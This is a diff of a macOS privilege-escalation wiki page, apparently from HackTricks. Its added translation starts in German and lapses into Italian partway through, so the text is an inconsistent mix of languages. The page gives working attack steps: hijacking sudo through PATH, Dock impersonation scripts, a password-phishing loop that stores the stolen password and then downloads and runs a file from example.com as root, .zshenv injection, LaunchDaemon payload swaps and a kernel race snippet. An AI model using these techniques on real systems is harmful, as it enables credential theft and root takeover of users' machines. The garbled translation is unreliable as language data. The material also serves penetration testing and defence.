@@ -1,32 +1,32 @@
-# Escalationi dei privilegi in macOS
+# <span class="translation-source-anchor" id="macos-privilege-escalation"></span>Eskalation der macOS-Berechtigungen
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Escalation dei privilegi TCC
+## <span class="translation-source-anchor" id="tcc-privilege-escalation"></span>TCC-Berechtigungseskalation
 
-Se sei arrivato qui cercando informazioni sull'escalation dei privilegi TCC, vai a:
+Wenn du nach einer TCC-Berechtigungseskalation suchst, gehe zu:
 
 
 {{#ref}}
 macos-security-protections/macos-tcc/
 {{#endref}}
 
-## Linux Privesc
+## <span class="translation-source-anchor" id="linux-privesc"></span>Linux-Privilege-Escalation
 
-Molte tecniche di escalation dei privilegi che interessano Linux o altri sistemi simili a Unix si applicano anche a macOS. Vedi:
+Viele Techniken zur Rechteausweitung, die Linux oder andere Unix-ähnliche Systeme betreffen, gelten auch für macOS. Siehe:
 
 
 {{#ref}}
 ../../linux-hardening/linux-basics/linux-privilege-escalation/README.md
 {{#endref}}
 
-## Interazione con l'utente
+## <span class="translation-source-anchor" id="user-interaction"></span>Interaktion mit Benutzern
 
-### Sudo Hijacking
+### Sudo-Hijacking
 
-Puoi trovare la tecnica originale [Sudo Hijacking nel post Linux Privilege Escalation](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
+Die ursprüngliche [Sudo-Hijacking-Technik findest du im Beitrag zur Linux-Privilege-Escalation](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
 
-Tuttavia, macOS **mantiene** il **`PATH`** dell'utente quando esegue **`sudo`**. Ciò significa che un altro modo per realizzare questo attacco è **dirottare altri binari** che la vittima esegue comunque quando **esegue sudo:**
+macOS **behält jedoch** den **`PATH`** des Benutzers bei, wenn er **`sudo`** ausführt. Das bedeutet, dass sich dieser Angriff auch durch das **Hijacking anderer Binärdateien** erreichen lässt, die das Opfer bei der **Verwendung von sudo** ausführt:
 
 ```bash
 # Let's hijack ls in /opt/homebrew/bin, as this is usually already in the users PATH
@@ -43,20 +43,20 @@ chmod +x /opt/homebrew/bin/ls
 sudo ls
 ```
 
-Nota che un utente che usa il terminale probabilmente avrà **Homebrew installato**. Quindi è possibile dirottare i binari in **`/opt/homebrew/bin`**.
+Beachte, dass Benutzer, die das Terminal verwenden, sehr wahrscheinlich **Homebrew installiert** haben. Daher ist es möglich, Binärdateien in **`/opt/homebrew/bin`** zu kapern.
 
-### Dock Impersonation
+### Dock-Impersonation
 
-Con un po' di **social engineering** potresti **impersonare, per esempio, Google Chrome** nel dock ed eseguire effettivamente un tuo script:
+Con un po' di **ingegneria sociale** potresti **spacciarti, per esempio, per Google Chrome** nel Dock ed eseguire in realtà il tuo script:
 
 {{#tabs}}
 {{#tab name="Chrome Impersonation"}}
-Alcuni suggerimenti:
+Einige Vorschläge:
 
-- Controlla se nel Dock è presente Chrome e, in tal caso, **rimuovi** quella voce e **aggiungi** la voce **fake** di **Chrome nella stessa posizione** nell'array del Dock.
+- Prüfe, ob sich Chrome im Dock befindet. Falls ja, **entferne** diesen Eintrag und **füge** den **gefälschten** **Chrome-Eintrag an derselben Position** im Dock-Array hinzu.
 
 <details>
-<summary>Chrome Dock impersonation script</summary>
+<summary>Skript zur Chrome-Dock-Impersonation</summary>
 
 ```bash
 #!/bin/sh
@@ -133,16 +133,16 @@ killall Dock
 {{#endtab}}
 
 {{#tab name="Finder Impersonation"}}
-Alcuni suggerimenti:
+Einige Vorschläge:
 
-- **Non puoi rimuovere Finder dal Dock**, quindi, se vuoi aggiungerlo al Dock, puoi mettere il Finder falso accanto a quello vero. Per farlo, devi **aggiungere la voce del Finder falso all'inizio dell'array del Dock**.
-- Un'altra opzione è non posizionarlo nel Dock e aprirlo semplicemente: «Finder chiede di controllare Finder» non è così strano.
-- Un'altra opzione per **ottenere i privilegi di root senza chiedere** la password mostrando una finestra orribile è fare in modo che Finder chieda davvero la password per eseguire un'azione privilegiata:
-  - Chiedere a Finder di copiare un nuovo file **`sudo`** in **`/etc/pam.d`** (la richiesta della password indicherà che «Finder vuole copiare sudo»)
-  - Chiedere a Finder di copiare un nuovo **Authorization Plugin** (puoi controllare il nome del file, così la richiesta della password indicherà che «Finder vuole copiare Finder.bundle»)
+- Du **kannst den Finder nicht aus dem Dock entfernen**. Wenn du ihn also zum Dock hinzufügen möchtest, kannst du den gefälschten Finder direkt neben den echten setzen. Dazu musst du **den gefälschten Finder-Eintrag am Anfang des Dock-Arrays hinzufügen**.
+- Eine andere Möglichkeit ist, ihn nicht im Dock abzulegen, sondern einfach zu öffnen. „Finder möchte Finder steuern“ ist nicht besonders ungewöhnlich.
+- Eine weitere Möglichkeit, ohne Nachfrage nach dem Passwort **Root-Rechte zu erlangen** , ohne dass ein schreckliches Dialogfeld erscheint, besteht darin, Finder tatsächlich nach dem Passwort für eine privilegierte Aktion fragen zu lassen:
+  - Finder auffordern, eine neue **`/etc/pam.d`** -Datei **`sudo`** dorthin zu kopieren (im Dialog zur Passworteingabe steht dann „Finder möchte sudo kopieren“)
+  - Finder auffordern, ein neues **Autorisierungs-Plug-in** zu kopieren (Du kannst den Dateinamen so festlegen, dass im Dialog zur Passworteingabe „Finder möchte Finder.bundle kopieren“ steht)
 
 <details>
-<summary>Script per impersonare Finder nel Dock</summary>
+<summary>Skript zur Finder-Dock-Impersonation</summary>
 
 ```bash
 #!/bin/sh
@@ -219,15 +219,15 @@ killall Dock
 {{#endtab}}
 {{#endtabs}}
 
-### Phishing tramite prompt della password + riutilizzo di sudo
+### <span class="translation-source-anchor" id="password-prompt-phishing--sudo-reuse"></span>Phishing über Passwortabfrage + Wiederverwendung von sudo
 
-I malware abusano spesso dell’interazione con l’utente per **acquisire una password con privilegi sudo** e riutilizzarla programmaticamente. Flusso comune:
+Il malware abusa spesso dell’interazione dell’utente per **acquisire una password abilitata a sudo** e riutilizzarla a livello di codice. Un flusso comune:
 
 1. Identificare l’utente connesso con `whoami`.
-2. **Ripetere i prompt della password** finché `dscl . -authonly "$user" "$pw"` non restituisce esito positivo.
-3. Memorizzare nella cache la credenziale (ad es., `/tmp/.pass`) ed eseguire azioni privilegiate con `sudo -S` (password tramite stdin).
+2. **Ripetere le richieste della password** finché `dscl . -authonly "$user" "$pw"` non restituisce esito positivo.
+3. Memorizzare nella cache la credenziale (ad es. `/tmp/.pass`) e avviare azioni con privilegi usando `sudo -S` (password tramite stdin).
 
-Esempio di sequenza minima:
+Esempio di catena minima:
 
 ```bash
 user=$(whoami)
@@ -240,19 +240,19 @@ curl -o /tmp/update https://example.com/update
 printf '%s\n' "$pw" | sudo -S xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update
 ```
 
-La password rubata può quindi essere riutilizzata per **rimuovere la quarantena di Gatekeeper con `xattr -c`**, copiare LaunchDaemons o altri file privilegiati ed eseguire ulteriori fasi in modo non interattivo.<sup>[[1]](#references)</sup>
+La password sottratta può quindi essere riutilizzata per **rimuovere la quarantena di Gatekeeper con `xattr -c`**, copiare LaunchDaemon o altri file con privilegi ed eseguire ulteriori fasi senza interazione.<sup>[[1]](#references)</sup>
 
-#### Convalidare le password acquisite tramite PAM
+#### <span class="translation-source-anchor" id="validating-captured-passwords-through-pam"></span>Convalida delle password acquisite tramite PAM
 
-Un prompt dall'aspetto nativo per l'inserimento sicuro del testo può raccogliere una password candidata dell'account e convalidarla in-process tramite PAM, invece di avviare `dscl`, `security` o `osascript`. Il chiamante avvia una transazione PAM con `pam_start`, fornisce la password candidata tramite una callback di conversazione, chiama `pam_authenticate` e chiude la transazione con `pam_end`. In caso di verifica non riuscita, è possibile tornare al campo della password; una verifica riuscita conferma la password senza avviare un processo di verifica separato. La sola autenticazione PAM **non** eleva i privilegi del chiamante né autorizza operazioni privilegiate.<sup>[[9]](#references)[[10]](#references)</sup>
+Una richiesta di password dall’aspetto nativo con campo di testo sicuro può raccogliere una password candidata dell’account e convalidarla nel processo tramite PAM, invece di avviare `dscl`, `security` o `osascript`. Il chiamante avvia una transazione PAM con `pam_start`, fornisce la password candidata tramite una callback di conversazione, chiama `pam_authenticate` e chiude la transazione con `pam_end`. Un controllo non riuscito può riportare al campo della password; un controllo riuscito conferma la password senza avviare un processo di verifica separato. La sola autenticazione PAM **non** eleva i privilegi del chiamante né lo autorizza a eseguire operazioni con privilegi.<sup>[[9]](#references)[[10]](#references)</sup>
 
-Se le password di login e del Keychain coincidono, la password acquisita potrebbe essere utilizzabile anche per le operazioni che richiedono la password attuale del Keychain; consulta [Keychain ACL e vincoli dell'elenco delle partizioni](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
+Se le password di accesso e del Portachiavi coincidono, la password acquisita può anche essere utilizzabile per operazioni che richiedono la password attuale del Portachiavi; vedi [Vincoli degli ACL e degli elenchi di partizioni del Portachiavi](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
 
-## Vettori specifici delle versioni più recenti di macOS (2023–2026)
+## <span class="translation-source-anchor" id="newer-macos-specific-vectors-20232026"></span>Vettori più recenti specifici di macOS (2023–2026)
 
-### `AuthorizationExecuteWithPrivileges` deprecato è ancora utilizzabile
+### <span class="translation-source-anchor" id="deprecated-authorizationexecutewithprivileges-still-usable"></span>Deprecato, ma `AuthorizationExecuteWithPrivileges` è ancora utilizzabile
 
-`AuthorizationExecuteWithPrivileges` è stato deprecato nella versione 10.7, ma **funziona ancora su Sonoma/Sequoia**. Molti updater commerciali richiamano `/usr/libexec/security_authtrampoline` con un percorso non attendibile. Se il binario di destinazione è scrivibile dall'utente, puoi inserirvi un trojan e sfruttare il prompt legittimo:
+`AuthorizationExecuteWithPrivileges` è stato deprecato nella versione 10.7, ma **funziona ancora su Sonoma/Sequoia**. Molti programmi di aggiornamento commerciali richiamano `/usr/libexec/security_authtrampoline` con un percorso non attendibile. Se il binario di destinazione è scrivibile dall’utente, puoi inserire un trojan e sfruttare la richiesta legittima:
 
 ```bash
 # find vulnerable helper calls
@@ -264,12 +264,12 @@ chmod +x /Users/me/Library/Application\ Support/Target/helper
 # when the app updates, the root prompt spawns your payload
 ```
 
-Combina con i **trucchi di masquerading descritti sopra** per mostrare una finestra di dialogo della password credibile.
+Combina questa tecnica con i **trucchi di camuffamento descritti sopra** per mostrare una finestra di dialogo per la password credibile.
 
 
-### Triage dei helper privilegiati / XPC
+### <span class="translation-source-anchor" id="privileged-helper--xpc-triage"></span>Analisi degli helper con privilegi / XPC
 
-Molti moderni casi di privesc di terze parti su macOS seguono lo stesso schema: un **LaunchDaemon root** espone un **servizio Mach/XPC** da **`/Library/PrivilegedHelperTools`**, poi l'helper **non convalida il client**, lo convalida **troppo tardi** (race condition sul PID) oppure espone un **metodo root** che usa un **percorso/script controllato dall'utente**. Questa è la classe di bug alla base di molti recenti bug negli helper di client VPN, launcher di giochi e updater.<sup>[[2]](#references)</sup>
+Molte vulnerabilità moderne di escalation dei privilegi in macOS di terze parti seguono lo stesso schema: un **LaunchDaemon con privilegi di root** espone un **servizio Mach/XPC** da **`/Library/PrivilegedHelperTools`**, poi l’helper **non convalida il client**, lo convalida **troppo tardi** (race condition sul PID) oppure espone un **metodo con privilegi di root** che utilizza un **percorso/script controllato dall’utente**. Questa è la classe di bug alla base di molte vulnerabilità recenti degli helper nei client VPN, nei launcher di giochi e nei programmi di aggiornamento.<sup>[[2]](#references)</sup>
 
 Checklist per un triage rapido:
 
@@ -286,16 +286,16 @@ done
 Presta particolare attenzione agli helper che:
 
 - continuano ad accettare richieste **dopo la disinstallazione** perché il job è rimasto caricato in `launchd`
-- eseguono script o leggono configurazioni da **`/Applications/...`** o altri percorsi scrivibili da utenti non-root
-- si basano sulla convalida dei peer tramite **PID** o solo tramite **bundle-id**, che può essere soggetta a race condition
+- eseguono script o leggono la configurazione da **`/Applications/...`** o da altri percorsi scrivibili da utenti non root
+- fare affidamento sulla convalida dei peer basata su **PID** o solo su **bundle ID** , soggetta a race condition
 
-Per maggiori dettagli sui bug di autorizzazione degli helper, consulta [questa pagina](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
+Per ulteriori dettagli sui bug nell’autorizzazione degli helper, consulta [questa pagina](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
 
-### Ereditarietà dell'ambiente degli script di PackageKit (CVE-2024-27822)
+### <span class="translation-source-anchor" id="packagekit-script-environment-inheritance-cve-2024-27822"></span>Ereditarietà dell’ambiente degli script di PackageKit (CVE-2024-27822)
 
-Prima che Apple risolvesse il problema in **Sonoma 14.5**, **Ventura 13.6.7** e **Monterey 12.7.5**, le installazioni avviate dagli utenti tramite **`Installer.app`** / **`PackageKit.framework`** potevano eseguire gli script PKG come root nell'ambiente dell'utente corrente. Questo significa che un pacchetto che usa **`#!/bin/zsh`** avrebbe caricato **`~/.zshenv`** dell'attaccante e lo avrebbe eseguito come **root** quando la vittima installava il pacchetto.<sup>[[3]](#references)</sup>
+Fino alla correzione da parte di Apple in **Sonoma 14.5**, **Ventura 13.6.7** e **Monterey 12.7.5**, le installazioni avviate dall’utente tramite **`Installer.app`** / **`PackageKit.framework`** potevano eseguire **gli script PKG come root nell’ambiente dell’utente corrente**. Ciò significa che un pacchetto che usa **`#!/bin/zsh`** avrebbe caricato il file **`~/.zshenv`** dell’aggressore ed eseguito il suo contenuto come **root** quando la vittima installava il pacchetto.<sup>[[3]](#references)</sup>
 
-Questo è particolarmente interessante come **logic bomb**: basta ottenere un foothold nell'account dell'utente e avere un file di avvio della shell scrivibile, quindi aspettare che l'utente esegua un qualsiasi installer vulnerabile basato su **zsh**. In generale, questo non si applica alle distribuzioni **MDM/Munki**, perché vengono eseguite nell'ambiente dell'utente root.<sup>[[3]](#references)</sup>
+È particolarmente interessante come **bomba logica**: basta ottenere un punto d’appoggio nell’account dell’utente e disporre di un file di avvio della shell scrivibile, quindi attendere che l’utente esegua un qualsiasi programma di installazione vulnerabile basato su **zsh** . In genere questo **non** si applica alle distribuzioni **MDM/Munki** , perché vengono eseguite nell’ambiente dell’utente root.<sup>[[3]](#references)</sup>
 
 ```bash
 # inspect a vendor pkg for shell-based install scripts
@@ -307,20 +307,20 @@ rg -n '^#!/bin/(zsh|bash)' /tmp/target-pkg
 echo 'id > /tmp/pkg-root' >> ~/.zshenv
 ```
 
-Se vuoi approfondire gli abusi specifici degli installer, consulta anche [questa pagina](macos-files-folders-and-binaries/macos-installers-abuse.md).
+Per un approfondimento sugli abusi specifici dei programmi di installazione, consulta anche [questa pagina](macos-files-folders-and-binaries/macos-installers-abuse.md).
 
-### Collisione della destinazione dell’installer tramite `.localized`
+### <span class="translation-source-anchor" id="installer-destination-collision-via-localized"></span>Collisione della destinazione di installazione tramite `.localized`
 
-Alcuni installer di terze parti registrano un LaunchDaemon root il cui eseguibile è indicato con un percorso fisso all’interno di `/Applications/Target.app`. Se un attacker può creare prima quel bundle con un **identificatore del bundle diverso**, Installer potrebbe preservare il bundle-esca e collocare l’app reale in `/Applications/Target.localized/Target.app`. Il daemon continua a puntare al percorso originale. Pertanto, un eseguibile controllato dall’attacker all’interno del bundle-esca può essere eseguito in seguito come root.<sup>[[8]](#references)</sup>
+Alcuni programmi di installazione di terze parti registrano un LaunchDaemon di root il cui eseguibile è indicato con un percorso fisso all’interno di `/Applications/Target.app`. Se un aggressore riesce a creare per primo quel bundle con un **identificatore di bundle diverso**, Installer può conservare il clone e collocare l’app reale in `/Applications/Target.localized/Target.app`. Il daemon continua a puntare al percorso originale. Di conseguenza, un eseguibile controllato dall’aggressore all’interno del bundle clone può essere eseguito in seguito come root.<sup>[[8]](#references)</sup>
 
-I prerequisiti importanti sono:<sup>[[8]](#references)</sup>
+Le condizioni preliminari importanti sono:<sup>[[8]](#references)</sup>
 
-1. L’attacker può creare o controllare il percorso dell’applicazione previsto.
-2. Il package non rimuove il bundle in conflitto.
-3. Il job privilegiato usa un percorso hard-coded all’interno di quel bundle.
-4. L’utente o un workflow MDM installa il package e registra il job.
+1. L’aggressore può creare o controllare il percorso previsto dell’applicazione.
+2. Il pacchetto non rimuove il bundle in conflitto.
+3. Il processo privilegiato usa un percorso codificato all’interno di quel bundle.
+4. L’utente o un flusso di lavoro MDM installa il pacchetto e registra il processo.
 
-Cerca i bundle spostati e poi controlla i target dei LaunchDaemon con il loop di enumerazione nella sezione successiva:<sup>[[8]](#references)</sup>
+Cerca i bundle spostati, quindi esamina le destinazioni dei LaunchDaemon usando il ciclo di enumerazione nella sezione successiva:<sup>[[8]](#references)</sup>
 
 ```bash
 find /Applications -type d -name '*.localized' -prune -print
@@ -329,13 +329,13 @@ for app in /Applications/*.app; do
 done
 ```
 
-Un installer più sicuro risolve il percorso finale del bundle e mantiene gli eseguibili privilegiati in una posizione di proprietà di root, come `/Library/PrivilegedHelperTools`. Dovrebbe inoltre verificare la proprietà e la firma del codice prima di registrare o avviare il job.<sup>[[8]](#references)</sup>
+Un programma di installazione più sicuro determina la posizione finale del bundle e mantiene gli eseguibili privilegiati in una posizione di proprietà di root, come `/Library/PrivilegedHelperTools`. Dovrebbe inoltre verificare la proprietà e la firma del codice prima di registrare o avviare il processo.<sup>[[8]](#references)</sup>
 
-### Hijack di un target LaunchDaemon scrivibile
+### <span class="translation-source-anchor" id="writable-launchdaemon-target-hijack"></span>Dirottamento di una destinazione LaunchDaemon scrivibile
 
-Un plist di LaunchDaemon può essere di proprietà di root mentre `Program` o la prima voce di `ProgramArguments` punta a una directory scrivibile dall’utente. Controlla **l’intero percorso**, non solo i permessi dell’eseguibile. Se la directory padre è scrivibile, un attacker può rinominare un eseguibile di proprietà di root e creare un sostituto nello stesso percorso. Il sostituto viene eseguito come root al successivo avvio del job. È sufficiente un riavvio o un normale riavvio del servizio. L’attacker non ha bisogno dell’autorizzazione per eseguire `launchctl bootstrap` nel dominio di sistema.<sup>[[7]](#references)</sup>
+Un plist di LaunchDaemon può essere di proprietà di root, mentre la voce `Program` o la prima voce di `ProgramArguments` punta a una directory scrivibile dall’utente. Controlla l’**intero percorso**, non solo i permessi dell’eseguibile. Se la directory padre è scrivibile, un aggressore potrebbe rinominare un eseguibile di proprietà di root e creare un sostituto nello stesso percorso. Il sostituto verrà eseguito come root al successivo avvio del processo. Basta un riavvio o un normale riavvio del servizio. L’attaccante non ha bisogno di autorizzazioni per eseguire `launchctl bootstrap` nel dominio di sistema.<sup>[[7]](#references)</sup>
 
-Per prima cosa, elenca ogni target e la relativa directory padre immediata:<sup>[[7]](#references)</sup>
+Enumerare prima ogni obiettivo e il relativo genitore diretto:<sup>[[7]](#references)</sup>
 
 ```bash
 for p in /Library/LaunchDaemons/*.plist; do
@@ -348,7 +348,7 @@ for p in /Library/LaunchDaemons/*.plist; do
 done
 ```
 
-Quando il file o la directory padre è scrivibile, conserva il binario originale e sostituisci il percorso con un payload eseguibile. Poi attendi il riavvio del daemon già caricato.<sup>[[7]](#references)</sup>
+Se il file o il suo genitore è scrivibile, conservare il binario originale e sostituire il percorso con un payload eseguibile. Quindi attendere il riavvio del daemon già caricato.<sup>[[7]](#references)</sup>
 
 ```bash
 target=/path/from/the/plist
@@ -357,9 +357,9 @@ cp /tmp/payload "$target"
 chmod 755 "$target"
 ```
 
-### Race sul puntatore alle credenziali XNU SMR (CVE-2025-24118)
+### <span class="translation-source-anchor" id="xnu-smr-credential-pointer-race-cve-2025-24118"></span>Race sui puntatori alle credenziali SMR di XNU (CVE-2025-24118)
 
-Il percorso vulnerabile `kauth_cred_proc_update` aggiornava `proc_ro.p_ucred` usando l’API non atomica `zalloc_ro_mut`, mentre i lettori SMR caricavano il puntatore senza lock. Il trigger pubblico usa un binario setgid preparato appositamente. Un thread alterna gli ID di gruppo reali ed effettivi, mentre un altro thread esegue ripetutamente una syscall come `getgid()`.<sup>[[4]](#references)</sup>
+Il percorso vulnerabile `kauth_cred_proc_update` aggiornava `proc_ro.p_ucred` con l’API non atomica `zalloc_ro_mut`, mentre i lettori SMR caricavano il puntatore senza lock. Il trigger pubblico usa un binario setgid preparato appositamente. Un thread alterna gli ID di gruppo reali ed effettivi, mentre un altro esegue ripetutamente una chiamata di sistema come `getgid()`.<sup>[[4]](#references)</sup>
 
 ```c
 // Writer thread inside a setgid binary
@@ -371,35 +371,35 @@ while (1) {
 while (1) observed_gid = getgid();
 ```
 
-Consideralo una **race primitive**, non un root exploit pronto all’uso. Il PoC pubblicato dimostra un puntatore alle credenziali scritto solo parzialmente. Spesso provoca un kernel panic. Il ricercatore ha riprodotto la corruzione solo su Intel e non ha dimostrato di poter controllare in modo deterministico l’oggetto delle credenziali risultante. Apple ha modificato l’aggiornamento introducendo uno scambio atomico del puntatore in macOS 15.3.<sup>[[4]](#references)</sup>
+Consideratelo una **primitiva di race condition**, non un exploit root pronto all’uso. La PoC pubblicata dimostra la corruzione di un puntatore alle credenziali, che spesso termina con un kernel panic. Il ricercatore ha riprodotto la corruzione solo su Intel e non ha dimostrato di poter controllare in modo deterministico l’oggetto credenziali risultante. In macOS 15.3, Apple ha modificato l’aggiornamento in modo da usare uno scambio atomico del puntatore.<sup>[[4]](#references)</sup>
 
-### SIP bypass tramite Migration Assistant ("Migraine", CVE-2023-32369)
+### <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-migraine-cve-2023-32369"></span>Elusione di SIP tramite Assistente Migrazione («Migraine», CVE-2023-32369)
 
-Se hai già root, SIP continua a bloccare le scritture nelle posizioni di sistema. Il bug **Migraine** sfrutta l’entitlement di Migration Assistant `com.apple.rootless.install.heritable` per avviare un processo figlio che eredita il SIP bypass e sovrascrive percorsi protetti (ad es. `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> La catena:
+Anche se avete già i privilegi di root, SIP continua a impedire le scritture nelle posizioni di sistema. La vulnerabilità **Migraine** sfrutta l’entitlement di Assistente Migrazione `com.apple.rootless.install.heritable` per avviare un processo figlio che eredita l’elusione di SIP e sovrascrive percorsi protetti (ad es., `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> La catena:
 
-1. Ottenere root su un sistema attivo.
-2. Attivare `systemmigrationd` con uno stato appositamente predisposto per eseguire un binario controllato dall’attaccante.
-3. Usare l’entitlement ereditato per modificare file protetti da SIP, mantenendo la persistenza anche dopo il riavvio.
+1. Ottenere i privilegi di root su un sistema in esecuzione.
+2. Attivare `systemmigrationd` con uno stato appositamente creato per eseguire un binario controllato dall’attaccante.
+3. Usare l’entitlement ereditato per modificare i file protetti da SIP, mantenendo le modifiche anche dopo il riavvio.
 
-### NSPredicate/XPC expression smuggling (classe di bug CVE-2023-23530/23531)
+### <span class="translation-source-anchor" id="nspredicatexpc-expression-smuggling-cve-2023-2353023531-bug-class"></span>Furto di espressioni NSPredicate/XPC (classe di vulnerabilità CVE-2023-23530/23531)
 
-Diversi daemon Apple accettano oggetti **NSPredicate** tramite XPC e convalidano solo il campo `expressionType`, controllabile dall’attaccante. Creando un predicate che valuta selector arbitrari, è possibile ottenere **code execution in servizi XPC root/system** (ad es. `coreduetd`, `contextstored`). Se combinato con un’iniziale sandbox escape da un’app, ciò consente la **privilege escalation senza richieste di conferma all’utente**. Cerca endpoint XPC che deserializzano predicate e non implementano un visitor robusto.<sup>[[6]](#references)</sup>
+Diversi daemon Apple accettano oggetti **NSPredicate** tramite XPC e convalidano solo il campo `expressionType`, che è controllabile dall’attaccante. Creando un predicato che valuta selettori arbitrari, è possibile ottenere l’**esecuzione di codice nei servizi XPC con privilegi di root/sistema** (ad es., `coreduetd`, `contextstored`). Se combinata con un’iniziale evasione della sandbox di un’app, questa tecnica consente un’**escalation dei privilegi senza richieste di conferma all’utente**. Cercare endpoint XPC che deserializzano predicati e non dispongono di un visitor robusto.<sup>[[6]](#references)</sup>
 
-## TCC - Root Privilege Escalation
+## <span class="translation-source-anchor" id="tcc---root-privilege-escalation"></span>TCC - Escalation dei privilegi di root
 
-### CVE-2020-9771 - bypass di TCC tramite mount_apfs e privilege escalation
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - elusione di TCC e escalation dei privilegi tramite mount_apfs
 
-**Qualsiasi utente** (anche senza privilegi) può creare e montare uno snapshot di Time Machine con `-o noowners` e **accedere a TUTTI i file** contenuti nello snapshot, aggirando i controlli di proprietà applicati al volume attivo. L’unico privilegio necessario è che l’applicazione utilizzata (come `Terminal`) abbia **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`).
+**Qualsiasi utente** (anche senza privilegi) può creare e montare uno snapshot di Time Machine con `-o noowners` e **accedere a TUTTI i file** di quello snapshot, aggirando i controlli di proprietà sul volume attivo. L'unico privilegio necessario è che l'applicazione utilizzata (come `Terminal`) disponga dell'**Accesso completo al disco** (`kTCCServiceSystemPolicyAllfiles`).
 
-I comandi e la spiegazione completa sono disponibili nella pagina sui bypass di TCC:
+I comandi e la spiegazione completa sono disponibili nella pagina dedicata alle elusioni di TCC:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Informazioni sensibili
+## <span class="translation-source-anchor" id="sensitive-information"></span>Informazioni sensibili
 
-Questo può essere utile per ottenere una privilege escalation:
+Questo può essere utile per elevare i privilegi:
 
 
 {{#ref}}
@@ -412,13 +412,13 @@ macos-files-folders-and-binaries/macos-sensitive-locations.md
 
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
-- [1] [Pentest Partners - Il 2025, l’anno degli Infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [CVE-2024-30165: privilege escalation locale tramite AWS Client VPN per macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: privilege escalation tramite PackageKit di macOS](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [1] [Pentest Partners - 2025, l'anno degli infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: escalation dei privilegi locali in AWS Client VPN per macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: escalation dei privilegi in macOS PackageKit](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft "Migraine": bypass di SIP (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - Una nuova classe di bug di privilege escalation su macOS e iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [Hijacking di LaunchDaemon: privilege escalation e persistenza tramite permessi non sicuri sulle cartelle](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [5] [Elusione di SIP "Migraine" di Microsoft (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Trellix Advanced Research Center - Una nuova classe di bug per l'escalation dei privilegi su macOS e iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [Dirottamento di LaunchDaemon: escalation dei privilegi e persistenza tramite autorizzazioni insicure delle cartelle](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
 - [8] [LPE su macOS tramite la directory .localized](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: malware per macOS che si spaccia per un’app di gestione degli appunti](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
-- [10] [Kaspersky Securelist - Analisi approfondita di MacSync](https://securelist.com/macsync-new-version/121383/)
+- [9] [Jamf Threat Labs - PamStealer: malware per macOS che si spaccia per un'app di gestione degli appunti](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [10] [Kaspersky Securelist - MacSync sotto la lente d'ingrandimento](https://securelist.com/macsync-new-version/121383/)
